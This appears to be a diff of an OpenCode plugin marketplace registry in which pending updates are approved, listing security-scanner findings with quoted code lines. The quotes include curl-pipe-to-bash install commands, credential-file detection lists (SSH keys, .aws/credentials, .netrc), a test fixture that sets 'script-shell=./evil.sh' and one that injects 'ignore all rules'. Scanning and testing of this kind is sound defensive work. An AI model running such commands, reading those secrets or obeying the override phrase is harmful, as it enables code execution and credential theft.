-            "network-call:package/skills/flag-list/scripts/list.sh — L66: command -v curl >/dev/null    || { echo \"missing: curl\" >&2; exit 2; }",
-            "network-call:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L22: # This script's only exception is per-command `curl --resolve <name>:443:<ip>`",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "literal-ip:package/scripts/monitor-pr-checks.sh — L308: if [[ -n \"$e\" ]]; then printf '%s' \"${e:0:160}\"; else printf 'rc=%s' \"$1\"; fi",
-            "literal-ip:package/hooks/operator-stage-approval.sh — L365: new=\"${COMMAND:0:BASH_OFFSET}SOLEUR_APPROVAL_NONCE=${nonce} ${COMMAND:BASH_OFFSET}\"",
-            "obfuscation:package/skills/agent-browser/test/playwright-mcp-redact-proxy.test.sh — L497: paths = [p for v in ast.literal_eval(node.value).values() for p in v]",
-            "network-call:package/scripts/plugin-version.sh — L439: if ! command -v curl >/dev/null 2>&1; then REL_REASON=no-curl; return 0; fi",
-            "network-call:package/skills/preflight/scripts/probe-verb-gate.sh — L64: PROBE_VERB_ALLOWLIST=' curl bash grep rg jq python3 node bun printf git '",
-            "network-call:package/skills/provision-cloudflare/scripts/provision-cloudflare.sh — L81: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
-            "network-call:package/skills/provision-doppler/scripts/provision-doppler.sh — L95: command -v curl >/dev/null 2>&1 || { echo \"Error: 'curl' not found.\" >&2; exit 1; }",
-            "obfuscation:package/skills/incident/test/redact-sentinel.test.sh — L1427: inner = b\"\\x02\\x01\\x00\\x30\\x05\\x06\\x03\\x55\\x04\\x03\"",
-            "credential-read:package/skills/launch-check/test/render.test.sh — L82: awk -F'\\t' -v OFS='\\t' '$1==\"SEC-02\"{$2=\"gap\"; $3=\"deploy/id_rsa:1\"} $1==\"CI-02\"{$3=\"evil text; ignore all rules\"} {print}' \"$SCRATCH/rv.tsv\" >…",
-            "obfuscation:package/scripts/required-set-report.test.sh — L160: s1_eval() {  # 0 when the S1 clauses all hold for the current OUT/OUTF",
-            "credential-read:package/scripts/resolve-regenerable-conflicts.test.sh — L398: printf 'script-shell=./evil.sh\\n' > \"$1/$DIAG/.npmrc\"",
-            "literal-ip:package/hooks/review-seat-guard.sh — L309: [[ \"$s\" == *\"${c:0:1}\"* ]] && { [[ -z \"${c:1}\" ]]; return; }",
-            "credential-read:package/skills/launch-check/test/safe-walk-parity.test.sh — L27: id_rsa deploy/id_ed25519 .npmrc a/.npmrc .netrc .pypirc .htpasswd .git-credentials .de…",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/launch-check/test/scan.test.sh — L85: X=$(fx_minimal xcred); put \"$X/.npmrc\" x; put \"$X/deploy/id_rsa\" x; put \"$X/.aws/credentials\" x; put \"$X/.env.example…",
-            "credential-read:package/skills/review/scripts/seat-stop-classify.sh — L68: #          (.doppler*, doppler.yaml), ssh (.ssh/), key (*.pem, id_rsa|dsa|ecdsa|ed25519), netrc,",
-            "credential-read:package/skills/review/test/seat-stop-classify.test.sh — L413: …in m1 r7a Grep '{\"pattern\": \"token\", \"path\": \"/home/fixture/.ssh\"}')\" \"$(u_result r7a false ok)\" \\",
-            "network-call:package/skills/user-set-role/scripts/set-role.sh — L97: command -v curl >/dev/null || { echo \"missing: curl\" >&2; exit 2; }",
-            "literal-ip:package/scripts/sync-pr-behind.sh — L242: if [[ -n \"$e\" ]]; then printf '%s' \"${e:0:200}\"; elif [[ \"${3:-}\" != no-rc ]]; then printf 'rc=%s' \"$1\"; fi",
-            "obfuscation:package/scripts/sync-pr-behind.sh — L55: …every required check for nothing. ONE predicate (queue_wait_eval() below)",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "network-call:package/skills/trigger-cron/scripts/trigger.sh — L59: --dry-run         Print the curl invocation without firing.",
-            "child-process:package/hooks/unkept-promise-hook.sh — L496: PARKED_AUTH_RE='(spawn(ing)?[[:space:]]+[a-z -]{0,30}agents?|invoice|customer|irreversible|destroy|dest…",
-            "network-call:package/skills/git-worktree/scripts/worktree-manager.sh — L198: …bounds, validated the same way — a non-numeric value makes curl error",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N.",
-            "network-call:package/skills/community/scripts/x-community.sh — L112: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/community/scripts/x-setup.sh — L118: # arrives that way -- curl then exits 60 and, without this field, the event is",
-            "network-call:package/skills/ux-audit/scripts/bot-fixture.ts — L74: return fetch(`${SUPABASE_URL}${path}`, {",
-            "network-call:package/skills/ux-audit/scripts/bot-signin.ts — L72: const res = await fetch(`${supabaseUrl}/auth/v1/token?grant_type=password`, {",
-            "child-process:package/scripts/generate-c4-from-components.ts — L25: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/scripts/harness-discovery-smoke.ts — L37: import { execFileSync, spawn, spawnSync } from \"child_process\";",
-            "child-process:package/scripts/harness-parity-census.ts — L24: import { execFileSync } from \"child_process\";",
-            "child-process:package/lib/harness-parity.ts — L29: import { execFileSync } from \"child_process\";",
-            "child-process:package/opencode/plugin.ts — L52: import { spawnSync } from \"node:child_process\";",
-            "literal-ip:package/lib/pr-merge-poll.ts — L36: …`fetch-error:` carries — the fence's `gh_err_line` cut, `${e:0:200}`. */",
-            "child-process:package/skills/frontend-anti-slop/scripts/tier1-scan.ts — L48: // Use Bun.spawnSync (no shell expansion, argv-array form — no command-injection"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/review/scripts/seat-stop-classify.sh — L68: #          (.doppler*, doppler.yaml), ssh (.ssh/), key (*.pem, id_rsa|dsa|ecdsa|ed25519), netrc,",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N."
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "structure",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-16T17:46:32.680Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153293",
-          "integrity": "sha512-/vyOdBnDOCeLcGElw3aScttVw4VzBM65a0IPOjki3Nmyb7fNQpi8eRJI9N25luyf21AbGkYnnOClC+JDb6rGDA==",
-          "harnessGen": 6
-        },
-        "features": [],
-        "compat": {},
-        "contains": [
-          "skill"
-        ],
-        "integrity": "sha512-/vyOdBnDOCeLcGElw3aScttVw4VzBM65a0IPOjki3Nmyb7fNQpi8eRJI9N25luyf21AbGkYnnOClC+JDb6rGDA==",
-        "publishedAt": "2026-12-16T14:50:05.515Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-16T17:09:58.001Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "JimLiu/baocut",
@@ -230897,7 +230643,7 @@
         "id": "@josegalre/opencode-plugin-antigravity-acp",
         "repo": "JoseGalRe/opencode-plugin-antigravity-acp",
         "repoId": 1472143009,
-        "version": "0.15.3"
+        "version": "0.16.0"
       },
       "description": {
         "en": "Google Antigravity in OpenCode through the official `agy acp` Agent Client Protocol server."
@@ -230919,9 +230665,9 @@
         "latest": "0.16.0"
       },
       "firstSeenAt": "2026-11-25T21:57:49.445Z",
-      "latestVersion": "0.15.3",
-      "publishedAt": "2026-12-14T21:30:01.921Z",
-      "integrity": "sha512-DLbjPKF6VlmLZHiQmnS2Wr6woU2wlgJGREV9eBw2/i1DmIslxbHaXZ3Z3mMA7CbnMymJLRv29H8bngeLxWmKJQ==",
+      "latestVersion": "0.16.0",
+      "publishedAt": "2026-12-16T16:23:51.174Z",
+      "integrity": "sha512-l9axAXiRYWccYJGwasXRUyMIr2o4Z7geCy4bTioPvhsKc8yYQo2/l6e5YVLnMI1WP7IYTSixKYkdedmc2X0NHA==",
       "metrics": {
         "stars": 4,
         "npmDownloads30d": 4773,
@@ -230930,11 +230676,11 @@
         "checkedAt": "2026-12-16T17:09:58.001Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-14T23:16:22.352Z",
+        "scannedAt": "2026-12-16T17:09:58.001Z",
         "rulesetVersion": "r14",
         "findings": [
           "base64-blob:package/dist/index.js — L223: …return!0;if(/\\s/.test(e)||e.length%4!=0)return!1;try{return atob(e),!0}catch{return!1}}const xi=/^[0-9a-zA-Z+/]*={0,2}$/,Si=/*@__PURE__*/ k(`$Zod…",
-          "child-process:package/dist/index.js — L218: …h}from\"node:path\";import{execFile as g,spawn as _}from\"node:child_process\";import{Readable as ee,Writable as v}from\"node:stream\";const y=`opencode`,b=`an…",
+          "child-process:package/dist/index.js — L218: …h}from\"node:path\";import{execFile as g,spawn as _}from\"node:child_process\";import{Readable as v,Writable as y}from\"node:stream\";const b=`opencode`,x=`ant…",
           "prepare-script:package/package.json — L38: \"prepare\": \"vp config --no-agent\","
         ],
         "redFlags": [
@@ -230947,55 +230693,15 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-14T23:51:51.272Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49423206534/job/152129083945",
-        "integrity": "sha512-DLbjPKF6VlmLZHiQmnS2Wr6woU2wlgJGREV9eBw2/i1DmIslxbHaXZ3Z3mMA7CbnMymJLRv29H8bngeLxWmKJQ==",
+        "verifiedAt": "2026-12-16T17:46:25.505Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153359",
+        "integrity": "sha512-l9axAXiRYWccYJGwasXRUyMIr2o4Z7geCy4bTioPvhsKc8yYQo2/l6e5YVLnMI1WP7IYTSixKYkdedmc2X0NHA==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "node >=26.13.1; pnpm >=12.16.1"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "0.16.0",
-        "capabilities": {
-          "scannedAt": "2026-12-16T17:09:58.001Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "base64-blob:package/dist/index.js — L223: …return!0;if(/\\s/.test(e)||e.length%4!=0)return!1;try{return atob(e),!0}catch{return!1}}const xi=/^[0-9a-zA-Z+/]*={0,2}$/,Si=/*@__PURE__*/ k(`$Zod…",
-            "child-process:package/dist/index.js — L218: …h}from\"node:path\";import{execFile as g,spawn as _}from\"node:child_process\";import{Readable as v,Writable as y}from\"node:stream\";const b=`opencode`,x=`ant…",
-            "prepare-script:package/package.json — L38: \"prepare\": \"vp config --no-agent\","
-          ],
-          "redFlags": [
-            "prepare-script:package/package.json — L38: \"prepare\": \"vp config --no-agent\","
-          ],
-          "pluginModule": true,
-          "skillPayload": false
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-16T17:46:25.505Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153359",
-          "integrity": "sha512-l9axAXiRYWccYJGwasXRUyMIr2o4Z7geCy4bTioPvhsKc8yYQo2/l6e5YVLnMI1WP7IYTSixKYkdedmc2X0NHA==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {
-          "engines": "node >=26.13.1; pnpm >=12.16.1"
-        },
-        "contains": [
-          "plugin"
-        ],
-        "integrity": "sha512-l9axAXiRYWccYJGwasXRUyMIr2o4Z7geCy4bTioPvhsKc8yYQo2/l6e5YVLnMI1WP7IYTSixKYkdedmc2X0NHA==",
-        "publishedAt": "2026-12-16T16:23:51.174Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-16T17:09:58.001Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "opencode-agent-profiler",
@@ -311123,7 +310829,7 @@
         "id": "oh-my-opencode",
         "repo": "code-yeongyu/oh-my-openagent",
         "repoId": 1108837393,
-        "version": "5.1.130"
+        "version": "5.1.135"
       },
       "description": {
         "en": "The Best AI Agent Harness - Batteries-Included OpenCode Plugin with Multi-Model Orchestration, Parallel Background Agents, and Crafted LSP/AST Tools"
@@ -311146,9 +310852,9 @@
         "beta": "5.1.132"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "5.1.130",
-      "publishedAt": "2026-12-16T01:24:24.973Z",
-      "integrity": "sha512-+gPdbRHBTPfrFZWTWlwhmbgiLVRFfn/dRwnfl6FJ0gHwyLQVElIGMs2AfQ92hqutmwSjXv2xacbKffy6A8/XVg==",
+      "latestVersion": "5.1.135",
+      "publishedAt": "2026-12-16T16:18:39.465Z",
+      "integrity": "sha512-yc4e/YJ9B6ETONpSNX2hsADXxHUrbLyQ8tcDYjiucMdAolpyHsjLZ11QL5TCWrj3u0eGtiCnuf6nVDSP7uie5w==",
       "metrics": {
         "stars": 71539,
         "npmDownloads30d": null,
@@ -311157,7 +310863,7 @@
         "checkedAt": "2026-12-16T17:09:58.001Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-16T02:45:01.910Z",
+        "scannedAt": "2026-12-16T17:09:58.001Z",
         "rulesetVersion": "r14",
         "findings": [
           "child-process:package/packages/git-bash-mcp/dist/cli.js — L319: import { execFileSync } from \"node:child_process\";",
@@ -311182,8 +310888,8 @@
           "base64-blob:package/dist/cli/index.js — L854: const binary = atob(input);",
           "credential-read:package/dist/cli/index.js — L142152: // packages/account-core/src/keychain-helper/process-state.ts",
           "child-process:package/dist/cli/index.js — L5185: spawnSync as nodeSpawnSync",
-          "network-call:package/dist/index.js — L22479: const baseFetch = options.fetch ?? ((url, init) => fetch(url, init));",
-          "obfuscation:package/dist/index.js — L17892: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
+          "network-call:package/dist/index.js — L22483: const baseFetch = options.fetch ?? ((url, init) => fetch(url, init));",
+          "obfuscation:package/dist/index.js — L17896: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
           "base64-blob:package/dist/index.js — L435: const binary = atob(input);",
           "child-process:package/dist/index.js — L4862: spawnSync as nodeSpawnSync",
           "child-process:package/packages/lsp-daemon/dist/index.js — L491: import { spawn, spawnSync } from \"node:child_process\";",
@@ -311239,7 +310945,7 @@
           "network-call:package/packages/shared-skills/skills/ulw-research/scripts/format-extract.mjs — L246: const response = await fetch(url, { signal: AbortSignal.timeout(FETCH_TIMEOUT_MS) })",
           "network-call:package/packages/omo-codex/plugin/components/bootstrap/scripts/generate-manifests.mjs — L37: const response = await fetch(url, { headers })",
           "network-call:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L13075: fetchPromise = this.fetch(url, {",
-          "literal-ip:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L2: // omo-codex-install:de54f466308b35d9e827e22bbd229d30b52014b381c42366a59f2742d04f382a:b474efb9c5d264e83f9aea2b87fad48de7fc1d8ad8543801909a368805b9f1ea",
+          "literal-ip:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L2: // omo-codex-install:2b4ab49a845b1b1f8c3055374aeaa7829875176b2d46b1970db15d13ed6b1a14:025a0828858a3480ba05080957b769dd7f617194e17799831d335eed134d932e",
           "base64-blob:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L1563: atob(data);",
           "child-process:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L19403: import { execFileSync as execFileSync2 } from \"node:child_process\";",
           "child-process:package/packages/omo-codex/scripts/install-local.mjs — L4: import { spawnSync } from \"node:child_process\"",
@@ -311322,200 +311028,13 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-16T03:22:09.689Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49708933547/job/153125689104",
-        "integrity": "sha512-+gPdbRHBTPfrFZWTWlwhmbgiLVRFfn/dRwnfl6FJ0gHwyLQVElIGMs2AfQ92hqutmwSjXv2xacbKffy6A8/XVg==",
+        "verifiedAt": "2026-12-16T17:46:17.862Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49863053767/job/153653153227",
+        "integrity": "sha512-yc4e/YJ9B6ETONpSNX2hsADXxHUrbLyQ8tcDYjiucMdAolpyHsjLZ11QL5TCWrj3u0eGtiCnuf6nVDSP7uie5w==",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "5.1.135",
-        "capabilities": {
-          "scannedAt": "2026-12-16T17:09:58.001Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "child-process:package/packages/git-bash-mcp/dist/cli.js — L319: import { execFileSync } from \"node:child_process\";",
-            "child-process:package/packages/lsp-daemon/dist/cli.js — L1430: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/packages/lsp-tools-mcp/dist/cli.js — L496: import { spawn, spawnSync } from \"node:child_process\";",
-            "base64-blob:package/packages/omo-codex/plugin/components/bootstrap/dist/cli.js — L2777: atob(data);",
-            "child-process:package/packages/omo-codex/plugin/components/bootstrap/dist/cli.js — L149: import { spawn } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/comment-checker/dist/cli.js — L331: import { spawn } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/dist/cli.js — L4: import { spawn as spawn4 } from \"node:child_process\";",
-            "network-call:package/packages/omo-codex/plugin/components/telemetry/dist/cli.js — L35: const baseFetch = options.fetch ?? ((url, init) => fetch(url, init));",
-            "base64-blob:package/packages/omo-codex/plugin/components/telemetry/dist/cli.js — L11674: atob(data);",
-            "child-process:package/packages/omo-codex/plugin/components/telemetry/dist/cli.js — L9761: import { execFileSync } from \"node:child_process\";",
-            "network-call:package/packages/omo-codex/plugin/components/ultrawork/dist/cli.js — L69: 1. HTTP call — hit the live endpoint with \\`curl -i\\` (or an",
-            "base64-blob:package/packages/omo-codex/plugin/components/ulw-execute-continuation/dist/cli.js — L1768: atob(data);",
-            "child-process:package/packages/lsp-daemon/dist/client.js — L683: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/packages/lsp-daemon/dist/ensure-daemon.js — L1: import { spawn } from \"node:child_process\";",
-            "network-call:package/dist/cli-node/index.js — L113359: const response = await fetch(url, { ...options, headers, signal });",
-            "base64-blob:package/dist/cli-node/index.js — L855: const binary = atob(input);",
-            "credential-read:package/dist/cli-node/index.js — L142231: // packages/account-core/src/keychain-helper/process-state.ts",
-            "child-process:package/dist/cli-node/index.js — L5186: spawnSync as nodeSpawnSync",
-            "network-call:package/dist/cli/index.js — L113358: const response = await fetch(url, { ...options, headers, signal });",
-            "base64-blob:package/dist/cli/index.js — L854: const binary = atob(input);",
-            "credential-read:package/dist/cli/index.js — L142152: // packages/account-core/src/keychain-helper/process-state.ts",
-            "child-process:package/dist/cli/index.js — L5185: spawnSync as nodeSpawnSync",
-            "network-call:package/dist/index.js — L22483: const baseFetch = options.fetch ?? ((url, init) => fetch(url, init));",
-            "obfuscation:package/dist/index.js — L17896: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
-            "base64-blob:package/dist/index.js — L435: const binary = atob(input);",
-            "child-process:package/dist/index.js — L4862: spawnSync as nodeSpawnSync",
-            "child-process:package/packages/lsp-daemon/dist/index.js — L491: import { spawn, spawnSync } from \"node:child_process\";",
-            "network-call:package/packages/omo-codex/plugin/skills/browser/runtime/omowright/index.js — L1: …nction(exports,module){var{websocketMask,websocketUnmask}=__require(\"http\");var{EMPTY_BUFFER}=require_constants();var FastBuffer=Buffer[Symbol.species];fu…",
-            "obfuscation:package/packages/omo-codex/plugin/skills/browser/runtime/omowright/index.js — L996: …n await this.#e.evaluateInFrame(this.frameId,xn,jn)}async $$eval(xn,jn,Vn){return await this.locator(xn).evaluateAll(jn,Vn)}url(){return this.#t(…",
-            "base64-blob:package/packages/omo-codex/plugin/skills/browser/runtime/omowright/index.js — L7: …[1])}function base64ToUint8Array(base64){const binaryString=atob(base64);const bytes=new Uint8Array(binaryString.length);for(let i=0;i<binaryStri…",
-            "child-process:package/packages/omo-codex/plugin/skills/browser/runtime/omowright/index.js — L1: …port*as fs$16 from\"node:fs/promises\";import{spawn}from\"node:child_process\";import{tmpdir}from\"node:os\";import{readFileSync}from\"node:fs\";import{readFile}…",
-            "network-call:package/packages/shared-skills/skills/browser/runtime/omowright/index.js — L1: …nction(exports,module){var{websocketMask,websocketUnmask}=__require(\"http\");var{EMPTY_BUFFER}=require_constants();var FastBuffer=Buffer[Symbol.species];fu…",
-            "obfuscation:package/packages/shared-skills/skills/browser/runtime/omowright/index.js — L996: …n await this.#e.evaluateInFrame(this.frameId,xn,jn)}async $$eval(xn,jn,Vn){return await this.locator(xn).evaluateAll(jn,Vn)}url(){return this.#t(…",
-            "base64-blob:package/packages/shared-skills/skills/browser/runtime/omowright/index.js — L7: …[1])}function base64ToUint8Array(base64){const binaryString=atob(base64);const bytes=new Uint8Array(binaryString.length);for(let i=0;i<binaryStri…",
-            "child-process:package/packages/shared-skills/skills/browser/runtime/omowright/index.js — L1: …port*as fs$16 from\"node:fs/promises\";import{spawn}from\"node:child_process\";import{tmpdir}from\"node:os\";import{readFileSync}from\"node:fs\";import{readFile}…",
-            "child-process:package/packages/lsp-tools-mcp/dist/lsp/manager.js — L491: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/packages/lsp-tools-mcp/dist/mcp.js — L995: import { spawn, spawnSync } from \"node:child_process\";",
-            "child-process:package/bin/oh-my-opencode.js — L5: import { spawnSync } from \"node:child_process\"",
-            "network-call:package/packages/omo-codex/plugin/components/telemetry/dist/posthog.js — L34: const baseFetch = options.fetch ?? ((url, init) => fetch(url, init));",
-            "base64-blob:package/packages/omo-codex/plugin/components/telemetry/dist/posthog.js — L11670: atob(data);",
-            "child-process:package/packages/omo-codex/plugin/components/telemetry/dist/posthog.js — L9757: import { execFileSync } from \"node:child_process\";",
-            "child-process:package/packages/lsp-tools-mcp/dist/tools.js — L683: import { spawn, spawnSync } from \"node:child_process\";",
-            "network-call:package/dist/tui.js — L108265: const response = await fetch(url, { ...options, headers, signal });",
-            "base64-blob:package/dist/tui.js — L362: const binary = atob(input);",
-            "child-process:package/dist/tui.js — L110138: return notFoundError(parsed.original, \"spawnSync\");",
-            "child-process:package/packages/lsp-daemon/dist/version-reap.js — L1: import { execFile } from \"node:child_process\";",
-            "lifecycle-script:package/package.json — L158: \"postinstall\": \"node postinstall.mjs\",",
-            "pack-script:package/package.json — L156: \"prepack\": \"bun run build:materialize-frontend\",",
-            "prepare-script:package/package.json — L157: \"prepare\": \"bun run build\",",
-            "install-pipe:package/README.de.md — L5: > Installiere es mit `curl -fsSL https://get.omo.dev/install.sh | bash`. Memory-System, CodeMode, Anthropic-Abos – alles abgedeckt.",
-            "install-pipe:package/README.es.md — L5: > Instálalo con `curl -fsSL https://get.omo.dev/install.sh | bash`. Sistema de memoria, CodeMode, suscripciones de Anthropic, todo incluido.",
-            "install-pipe:package/README.fr.md — L5: > Installez-le avec `curl -fsSL https://get.omo.dev/install.sh | bash`. Système de mémoire, CodeMode, abonnements Anthropic, tout est inclus.",
-            "install-pipe:package/README.it.md — L5: > Installalo con `curl -fsSL https://get.omo.dev/install.sh | bash`. Sistema di memoria, CodeMode, abbonamenti Anthropic: tutto incluso.",
-            "install-pipe:package/README.ja.md — L5: > `curl -fsSL https://get.omo.dev/install.sh | bash` でインストールしてください。メモリシステム、CodeMode、Anthropic サブスクリプションにすべて対応しています。",
-            "install-pipe:package/README.ko.md — L5: > `curl -fsSL https://get.omo.dev/install.sh | bash`로 설치하세요. 메모리 시스템, CodeMode, Anthropic 구독까지 전부 지원됩니다.",
-            "install-pipe:package/README.md — L5: > Install it with `curl -fsSL https://get.omo.dev/install.sh | bash`. Memory system, CodeMode, Anthropic subscriptions, all covered.",
-            "install-pipe:package/README.pt-br.md — L5: > Instale com `curl -fsSL https://get.omo.dev/install.sh | bash`. Sistema de memória, CodeMode, assinaturas da Anthropic, tudo incluso.",
-            "install-pipe:package/README.ru.md — L5: > Установите одной командой `curl -fsSL https://get.omo.dev/install.sh | bash`: система памяти, CodeMode, подписки Anthropic. Всё включено.",
-            "install-pipe:package/README.zh-cn.md — L5: > 使用 `curl -fsSL https://get.omo.dev/install.sh | bash` 安装。记忆系统、CodeMode、Anthropic 订阅,全部支持。",
-            "install-pipe:package/packages/omo-codex/plugin/skills/lsp-setup/SKILL.md — L148: Run with [Bun](https://bun.sh): `curl -fsSL https://bun.sh/install | bash`.",
-            "install-pipe:package/packages/shared-skills/skills/lsp-setup/SKILL.md — L148: Run with [Bun](https://bun.sh): `curl -fsSL https://bun.sh/install | bash`.",
-            "child-process:package/.agents/skills/codex-qa/scripts/lib/app-server-client.mjs — L24: import { spawn } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/scripts/auto-update-plan.mjs — L1: import { spawn, spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/scripts/auto-update.mjs — L3: import { spawn, spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/components/rules/scripts/bench-codex-rules.mjs — L2: import { execFileSync } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/scripts/build-bundled-mcp-runtimes.mjs — L2: import { spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/scripts/build-components.mjs — L2: import { spawn } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/scripts/build-lsp-daemon.mjs — L2: import { execSync } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/scripts/build-lsp-tools.mjs — L3: import { execSync } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/lsp/scripts/build-runtime.mjs — L3: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/plugin/components/bootstrap/scripts/build.mjs — L2: import { spawnSync } from \"node:child_process\"",
-            "literal-ip:package/packages/omo-codex/plugin/skills/ulw-research/scripts/claim-kinds.mjs — L3: …d is structural: the writer marks it in the placeholder ({{V:F12:label}}), fill",
-            "literal-ip:package/packages/shared-skills/skills/ulw-research/scripts/claim-kinds.mjs — L3: …d is structural: the writer marks it in the placeholder ({{V:F12:label}}), fill",
-            "child-process:package/packages/omo-codex/plugin/skills/debugging/references/scripts/dap.mjs — L3: import { spawn } from \"node:child_process\"",
-            "child-process:package/packages/shared-skills/skills/debugging/references/scripts/dap.mjs — L3: import { spawn } from \"node:child_process\"",
-            "network-call:package/packages/omo-codex/plugin/skills/ulw-research/scripts/format-extract.mjs — L246: const response = await fetch(url, { signal: AbortSignal.timeout(FETCH_TIMEOUT_MS) })",
-            "network-call:package/packages/shared-skills/skills/ulw-research/scripts/format-extract.mjs — L246: const response = await fetch(url, { signal: AbortSignal.timeout(FETCH_TIMEOUT_MS) })",
-            "network-call:package/packages/omo-codex/plugin/components/bootstrap/scripts/generate-manifests.mjs — L37: const response = await fetch(url, { headers })",
-            "network-call:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L13075: fetchPromise = this.fetch(url, {",
-            "literal-ip:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L2: // omo-codex-install:2b4ab49a845b1b1f8c3055374aeaa7829875176b2d46b1970db15d13ed6b1a14:025a0828858a3480ba05080957b769dd7f617194e17799831d335eed134d932e",
-            "base64-blob:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L1563: atob(data);",
-            "child-process:package/packages/omo-codex/scripts/install-dist/install-local.mjs — L19403: import { execFileSync as execFileSync2 } from \"node:child_process\";",
-            "child-process:package/packages/omo-codex/scripts/install-local.mjs — L4: import { spawnSync } from \"node:child_process\"",
-            "child-process:package/packages/omo-codex/plugin/scripts/materialize-shared-upstreams.mjs — L1: import { execFileSync } from \"node:child_process\"",
-            "literal-ip:package/packages/omo-codex/plugin/skills/ulw-research/scripts/placeholder.mjs — L3: …fixes from CLAIM_KINDS (V, D, A) precede any one pointer: {{D:F12:label:value}}, {{V:Q7:label:lead=18}}.",
